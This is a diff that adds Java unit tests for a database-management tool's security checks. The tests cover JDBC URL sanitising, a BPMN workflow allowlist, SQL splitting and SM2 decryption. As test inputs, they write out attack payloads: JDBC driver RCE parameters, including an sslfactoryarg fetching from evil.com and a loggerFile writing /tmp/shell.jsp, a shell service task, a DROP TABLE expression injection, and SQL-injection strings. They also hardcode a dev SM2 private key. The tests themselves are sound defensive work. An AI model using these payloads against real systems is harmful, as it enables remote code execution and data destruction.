@@ -8,14 +8,18 @@ import com.wmdb.model.DbInstance;
 import com.wmdb.model.SysUser;
 import com.wmdb.security.DbCredentialCrypto;
 import com.wmdb.security.JdbcUrlSecurityValidator;
+import com.wmdb.security.JwtBlacklistService;
 import com.wmdb.security.JwtTokenResolver;
 import com.wmdb.security.OpenApiInterceptor;
 import com.wmdb.security.OpenApiProperties;
 import com.wmdb.security.OutboundUrlValidator;
 import com.wmdb.security.SmUtils;
 import com.wmdb.service.AuditService;
+import com.wmdb.service.AuthService;
+import com.wmdb.service.DbInstanceService;
 import com.wmdb.service.SqlQueryService;
 import com.wmdb.service.StorageService;
+import com.wmdb.service.TargetDataSourceManager;
 import com.wmdb.service.WorkflowService;
 import com.wmdb.utils.BoundedTtlCache;
 import com.wmdb.utils.SqlSplitUtils;
@@ -31,6 +35,7 @@ import java.util.Collections;
 import java.util.HashMap;
 import java.util.List;
 import java.util.Map;
+import java.util.concurrent.atomic.AtomicReference;
 
 import static org.junit.jupiter.api.Assertions.*;
 
@@ -456,5 +461,288 @@ public class SecurityAndPerfUnitTest {
         DbCredentialCrypto prodCrypto = new DbCredentialCrypto(prodEnv);
         assertThrows(IllegalStateException.class, prodCrypto::initAndValidate,
                 "Production profile must fail fast when WMDB_DB_AES_KEY is not configured");
+    }
+
+    // =========================================================================
+    // BC1: SM2 Fail-Closed 解密与动态配置开关
+    // =========================================================================
+
+    @Test
+    void testSm2FailClosedDecryptionAndCryptoConfig() {
+        String devPriv = "3ff785ed8c545e64fe89877c5d095c4b5c7f9b07553239f63b7f202361a01cb4";
+        String devPub = "04fea943c0bb2c03cefbf0e26eab00b5c7266c3fb7f47e8e80401a2b614315f2b89b0ba40eea69d3322e9942b317a7ecf8415ed7c73b026c02e3f568f0acdcc94e";
+        try {
+            SmUtils.configureSm2(devPriv, devPub);
+            assertTrue(SmUtils.isSm2Enabled());
+            assertEquals(devPub, SmUtils.getSm2PublicKey());
+
+            // 明文密码直接放行
+            assertEquals("PlainPass#2026", AuthService.resolvePlainPassword("PlainPass#2026"));
+
+            // 合法 SM2 密文正确解密
+            String validCipher = SmUtils.sm2Encrypt("Secret#2026");
+            assertTrue(SmUtils.isLikelySm2Cipher(validCipher));
+            assertEquals("Secret#2026", AuthService.resolvePlainPassword(validCipher));
+
+            // 损坏或密钥不匹配的 SM2 密文必须 fail-closed 抛错，绝不回退原始密文
+            String corruptedCipher = "04" + "a".repeat(200);
+            assertThrows(BusinessException.class, () -> AuthService.resolvePlainPassword(corruptedCipher),
+                    "Corrupted SM2 ciphertext must fail closed and never fall back to raw ciphertext");
+
+            // 生产环境未配置独立密钥禁用 SM2 后，isSm2Enabled=false 且携带 SM2 密文必须 fail-closed
+            SmUtils.disableDefaultSm2ForProduction();
+            assertFalse(SmUtils.isSm2Enabled());
+            assertEquals("", SmUtils.getSm2PublicKey());
+            assertThrows(BusinessException.class, () -> AuthService.resolvePlainPassword(validCipher),
+                    "Incoming SM2 ciphertext while SM2 is disabled must fail closed");
+            assertEquals("PlainPass#2026", AuthService.resolvePlainPassword("PlainPass#2026"));
+        } finally {
+            SmUtils.configureSm2(devPriv, devPub);
+        }
+    }
+
+    // =========================================================================
+    // BC2: Flowable 7 BPMN 严格白名单与安全条件表达式语法校验
+    // =========================================================================
+
+    @Test
+    void testWorkflowBpmnStrictAllowlistAndSafeConditions() {
+        // 合法安全条件表达式应通过
+        String validCondXml = """
+                <?xml version="1.0" encoding="UTF-8"?>
+                <bpmn2:definitions xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+                                   xmlns:bpmn2="http://www.omg.org/spec/BPMN/20100524/MODEL">
+                  <bpmn2:process id="p_safe" isExecutable="true">
+                    <bpmn2:startEvent id="s1"/>
+                    <bpmn2:exclusiveGateway id="g1"/>
+                    <bpmn2:userTask id="u1" name="DBA Approval"/>
+                    <bpmn2:endEvent id="e1"/>
+                    <bpmn2:sequenceFlow id="f1" sourceRef="s1" targetRef="g1"/>
+                    <bpmn2:sequenceFlow id="f2" sourceRef="g1" targetRef="u1">
+                      <bpmn2:conditionExpression xsi:type="tFormalExpression"><![CDATA[${riskScore >= 80 && (env == 'PROD' || ticketType == 'DDL')}]]></bpmn2:conditionExpression>
+                    </bpmn2:sequenceFlow>
+                    <bpmn2:sequenceFlow id="f3" sourceRef="u1" targetRef="e1"/>
+                  </bpmn2:process>
+                </bpmn2:definitions>
+                """;
+        assertDoesNotThrow(() -> WorkflowService.validateBpmnXml(validCondXml));
+
+        // serviceTask flowable:type="shell" 必须被拒绝
+        String shellTaskXml = """
+                <?xml version="1.0" encoding="UTF-8"?>
+                <bpmn2:definitions xmlns:bpmn2="http://www.omg.org/spec/BPMN/20100524/MODEL" xmlns:flowable="http://flowable.org/bpmn">
+                  <bpmn2:process id="p_shell">
+                    <bpmn2:serviceTask id="t_shell" flowable:type="shell">
+                      <bpmn2:extensionElements>
+                        <flowable:field name="command" stringValue="id"/>
+                      </bpmn2:extensionElements>
+                    </bpmn2:serviceTask>
+                  </bpmn2:process>
+                </bpmn2:definitions>
+                """;
+        assertThrows(BusinessException.class, () -> WorkflowService.validateBpmnXml(shellTaskXml));
+
+        // conditionExpression 中调用 Spring Bean (${jdbcTemplate...}) 必须被拒绝
+        String springBeanExprXml = """
+                <?xml version="1.0" encoding="UTF-8"?>
+                <bpmn2:definitions xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+                                   xmlns:bpmn2="http://www.omg.org/spec/BPMN/20100524/MODEL">
+                  <bpmn2:process id="p_bean">
+                    <bpmn2:sequenceFlow id="f1" sourceRef="g1" targetRef="u1">
+                      <bpmn2:conditionExpression xsi:type="tFormalExpression">${jdbcTemplate.execute('DROP TABLE sys_user')}</bpmn2:conditionExpression>
+                    </bpmn2:sequenceFlow>
+                  </bpmn2:process>
+                </bpmn2:definitions>
+                """;
+        assertThrows(BusinessException.class, () -> WorkflowService.validateBpmnXml(springBeanExprXml));
+
+        String springBeanPropXml = """
+                <?xml version="1.0" encoding="UTF-8"?>
+                <bpmn2:definitions xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+                                   xmlns:bpmn2="http://www.omg.org/spec/BPMN/20100524/MODEL">
+                  <bpmn2:process id="p_bean_prop">
+                    <bpmn2:sequenceFlow id="f1" sourceRef="g1" targetRef="u1">
+                      <bpmn2:conditionExpression xsi:type="tFormalExpression">${jdbcTemplate.dataSource != null}</bpmn2:conditionExpression>
+                    </bpmn2:sequenceFlow>
+                  </bpmn2:process>
+                </bpmn2:definitions>
+                """;
+        assertThrows(BusinessException.class, () -> WorkflowService.validateBpmnXml(springBeanPropXml));
+
+        // 属性值藏匿 JUEL 表达式必须被拒绝
+        String attrExprXml = """
+                <?xml version="1.0" encoding="UTF-8"?>
+                <bpmn2:definitions xmlns:bpmn2="http://www.omg.org/spec/BPMN/20100524/MODEL">
+                  <bpmn2:process id="p_attr">
+                    <bpmn2:userTask id="u1" name="${1+1}"/>
+                  </bpmn2:process>
+                </bpmn2:definitions>
+                """;
+        assertThrows(BusinessException.class, () -> WorkflowService.validateBpmnXml(attrExprXml));
+
+        // 其他可执行节点 sendTask / callActivity / businessRuleTask 必须被拒绝
+        String sendTaskXml = """
+                <?xml version="1.0" encoding="UTF-8"?>
+                <bpmn2:definitions xmlns:bpmn2="http://www.omg.org/spec/BPMN/20100524/MODEL">
+                  <bpmn2:process id="p_send"><bpmn2:sendTask id="st1"/></bpmn2:process>
+                </bpmn2:definitions>
+                """;
+        assertThrows(BusinessException.class, () -> WorkflowService.validateBpmnXml(sendTaskXml));
+    }
+
+    // =========================================================================
+    // BC3: JdbcUrlSecurityValidator 白名单、编码绕过、主机元组与 PG sslfactory 拦截
+    // =========================================================================
+
+    @Test
+    void testJdbcUrlSecurityValidatorAllowlistAndBypasses() {
+        // URL 编码参数名绕过 query%49nterceptors 必须被拦截
+        assertThrows(BusinessException.class, () -> JdbcUrlSecurityValidator.sanitizeJdbcUrl(
+                "mysql", "jdbc:mysql://10.0.1.5:3306/db?query%49nterceptors=com.evil.Exploit"));
+
+        // MySQL 主机元组语法 (host=...,queryInterceptors=...) 必须被拦截
+        assertThrows(BusinessException.class, () -> JdbcUrlSecurityValidator.sanitizeJdbcUrl(
+                "mysql", "jdbc:mysql://(host=10.0.1.5,port=3306,queryInterceptors=com.evil.Exploit)/db"));
+
+        // PostgreSQL sslfactory / sslfactoryarg / sslpasswordcallback / loggerFile 必须被拦截
+        assertThrows(BusinessException.class, () -> JdbcUrlSecurityValidator.sanitizeJdbcUrl(
+                "postgresql", "jdbc:postgresql://10.0.1.5:5432/db?sslfactory=org.springframework.context.support.ClassPathXmlApplicationContext"));
+        assertThrows(BusinessException.class, () -> JdbcUrlSecurityValidator.sanitizeJdbcUrl(
+                "postgresql", "jdbc:postgresql://10.0.1.5:5432/db?sslfactoryarg=http://evil.com/pwn.xml"));
+        assertThrows(BusinessException.class, () -> JdbcUrlSecurityValidator.sanitizeJdbcUrl(
+                "postgresql", "jdbc:postgresql://10.0.1.5:5432/db?sslpasswordcallback=com.evil.Callback"));
+        assertThrows(BusinessException.class, () -> JdbcUrlSecurityValidator.sanitizeJdbcUrl(
+                "postgresql", "jdbc:postgresql://10.0.1.5:5432/db?loggerFile=/tmp/shell.jsp"));
+
+        // PostgreSQL 强制覆写 preferQueryMode=extended
+        String pgSanitized = JdbcUrlSecurityValidator.sanitizeJdbcUrl(
+                "postgresql", "jdbc:postgresql://10.0.1.5:5432/appdb?preferQueryMode=simple&ssl=false&currentSchema=public");
+        assertTrue(pgSanitized.contains("preferQueryMode=extended"));
+        assertFalse(pgSanitized.contains("preferQueryMode=simple"));
+
+        // 非白名单未知参数必须被拦截
+        assertThrows(BusinessException.class, () -> JdbcUrlSecurityValidator.sanitizeJdbcUrl(
+                "mysql", "jdbc:mysql://10.0.1.5:3306/db?unknownCustomDriverOption=true"));
+    }
+
+    // =========================================================================
+    // BH2: 方言感知 SqlSplitUtils (PG \' 多语句拆分 & $tag$) + EXPLAIN /*x*/ ANALYZE 拦截
+    // =========================================================================
+
+    @Test
+    void testDialectAwareSqlSplitAndExplainAnalyzeBypass() {
+        // PostgreSQL 禁用反斜杠转义：'\' 后分号必须正确拆分出 DROP TABLE 语句（对比 MySQL 反斜杠转义会将其吞入单语句）
+        List<String> pgStmts = SqlSplitUtils.split("SELECT '\\'; DROP TABLE users;", "postgresql");
+        assertEquals(2, pgStmts.size(), "PostgreSQL must not treat \\' as escaped quote");
+        assertTrue(pgStmts.get(1).toUpperCase().startsWith("DROP TABLE"));
+        List<String> pgCommentSmuggle = SqlSplitUtils.split("SELECT '\\'; DROP TABLE users;--'", "postgresql");
+        assertTrue(pgCommentSmuggle.size() >= 2 && pgCommentSmuggle.get(1).toUpperCase().startsWith("DROP TABLE"));
+        assertEquals(1, SqlSplitUtils.split("SELECT '\\'; DROP TABLE users;--'", "mysql").size(),
+                "MySQL mode still treats \\' as escaped single quote");
+
+        // PostgreSQL 美元引号 $tag$...$tag$ 内的分号必须保持单条语句
+        List<String> pgDollar = SqlSplitUtils.split("SELECT $body$hello; 'still string'$body$ AS msg;", "postgresql");
+        assertEquals(1, pgDollar.size(), "Semicolon inside PostgreSQL $tag$...$tag$ must stay 1 statement");
+
+        // PostgreSQL 多语句注入必须被只读校验拦截
+        assertThrows(BusinessException.class, () ->
+                SqlQueryService.validateReadOnlySql("SELECT '\\'; DROP TABLE users;--'", false, "postgresql"));
+
+        // 注释混淆 EXPLAIN /*x*/ ANALYZE 及 PG EXPLAIN (/*x*/ ANALYZE) 必须被拦截
+        assertThrows(BusinessException.class, () ->
+                SqlQueryService.validateReadOnlySql("EXPLAIN /*x*/ ANALYZE SELECT 1", true, "mysql"));
+        assertThrows(BusinessException.class, () ->
+                SqlQueryService.validateReadOnlySql("EXPLAIN (/*x*/ ANALYZE true) SELECT 1", true, "postgresql"));
+
+        // allowExplain=false 必须拒绝 EXPLAIN，但仍允许合法 SELECT / DESC
+        assertThrows(BusinessException.class, () ->
+                SqlQueryService.validateReadOnlySql("EXPLAIN SELECT 1", false, "mysql"));
+        assertDoesNotThrow(() ->
+                SqlQueryService.validateReadOnlySql("SELECT id, name FROM users WHERE id = 1", false, "postgresql"));
+    }
+
+    // =========================================================================
+    // BM6: OutboundUrlValidator Ollama 严格限定 11434 端口（拒绝 port -1 / 80）
+    // =========================================================================
+
+    @Test
+    void testOutboundUrlValidatorOllamaStrictPort11434() {
+        OutboundUrlValidator validator = new OutboundUrlValidator(false, true);
+        assertNotNull(validator.validate("http://127.0.0.1/api", true),
+                "Local Ollama whitelist must reject default port (-1 / 80)");
+        assertNotNull(validator.validate("http://localhost/api/tags", true),
+                "Local Ollama whitelist must reject localhost without explicit port 11434");
+        assertNotNull(validator.validate("http://127.0.0.1:8080/api", true),
+                "Local Ollama whitelist must reject non-11434 ports");
+        assertNull(validator.validate("http://127.0.0.1:11434/api/chat", true),
+                "Explicit http://127.0.0.1:11434 should be allowed when local Ollama is enabled");
+    }
+
+    // =========================================================================
+    // BH4: TenantContextHolder 普通 ThreadLocal 不向子线程继承 + peekTenantId()
+    // =========================================================================
+
+    @Test
+    void testTenantContextHolderNonInheritanceAndPeek() throws Exception {
+        TenantContextHolder.clear();
+        assertNull(TenantContextHolder.peekTenantId(), "Unset peekTenantId() must return null");
+        assertEquals("1", TenantContextHolder.getTenantId(), "Unset getTenantId() must default to 1");
+
+        TenantContextHolder.setTenantId("tenant-alpha");
+        assertEquals("tenant-alpha", TenantContextHolder.peekTenantId());
+        assertEquals("tenant-alpha", TenantContextHolder.getTenantId());
+
+        AtomicReference<String> childPeek = new AtomicReference<>("UNSET");
+        AtomicReference<String> childGet = new AtomicReference<>("UNSET");
+        Thread child = new Thread(() -> {
+            childPeek.set(TenantContextHolder.peekTenantId());
+            childGet.set(TenantContextHolder.getTenantId());
+        });
+        child.start();
+        child.join(3000L);
+
+        assertNull(childPeek.get(), "Plain ThreadLocal must NOT inherit parent tenant into child thread");
+        assertEquals("1", childGet.get(), "Child thread getTenantId() must default safely to 1");
+
+        TenantContextHolder.clear();
+        assertNull(TenantContextHolder.peekTenantId());
+    }
+
+    // =========================================================================
+    // BM5 / BM8 / BL2 / BL3: 驱动解析回退、SQL 密码字面量净化、JWT 黑名单 TTL 上限与租户部署缓存隔离
+    // =========================================================================
+
+    @Test
+    void testDriverFallbackPasswordLiteralBlacklistTtlAndWorkflowTenantCache() {
+        // BM5: oceanbase + jdbc:mysql:// 使用 MySQL 驱动，opengauss 缺失专有驱动回退 PostgreSQL 驱动
+        assertEquals("com.mysql.cj.jdbc.Driver",
+                TargetDataSourceManager.resolveDriverClassName("oceanbase", "jdbc:mysql://10.0.0.1:2881/db"));
+        assertEquals("org.postgresql.Driver",
+                TargetDataSourceManager.resolveDriverClassName("opengauss", "jdbc:postgresql://10.0.0.1:5432/db"));
+
+        // BM8: sanitizeSqlPasswordLiteral 拒绝反斜杠并采用标准 '' 转义
+        assertEquals("p''wd!", DbInstanceService.sanitizeSqlPasswordLiteral("p'wd!"));
+        assertThrows(BusinessException.class, () -> DbInstanceService.sanitizeSqlPasswordLiteral("bad\\pass"));
+
+        // BL2: JwtBlacklistService TTL 上限 >= 7天 且响应超长配置过期时间
+        JwtBlacklistService defaultBl = new JwtBlacklistService(null, 7200_000L);
+        assertEquals(7L * 24 * 3600 * 1000, defaultBl.getMaxBlacklistTtlMillis());
+        long thirtyDays = 30L * 24 * 3600 * 1000;
+        JwtBlacklistService longBl = new JwtBlacklistService(null, thirtyDays);
+        assertEquals(thirtyDays, longBl.getMaxBlacklistTtlMillis());
+
+        // BL3: WorkflowService 部署缓存按租户隔离
+        WorkflowService wf = new WorkflowService();
+        String safeXml = wf.getPresetTemplates().get(0).getBpmnXml();
+        TenantContextHolder.setTenantId("tenant-a");
+        wf.deployBpmn("flow_iso_test", safeXml);
+        assertTrue(wf.isProcessDeployed("flow_iso_test"));
+
+        TenantContextHolder.setTenantId("tenant-b");
+        assertFalse(wf.isProcessDeployed("flow_iso_test"), "Deployment cache must be isolated by tenantId");
+
+        TenantContextHolder.setTenantId("tenant-a");
+        wf.terminateBpmn("flow_iso_test", null);
+        assertFalse(wf.isProcessDeployed("flow_iso_test"));
     }
 }
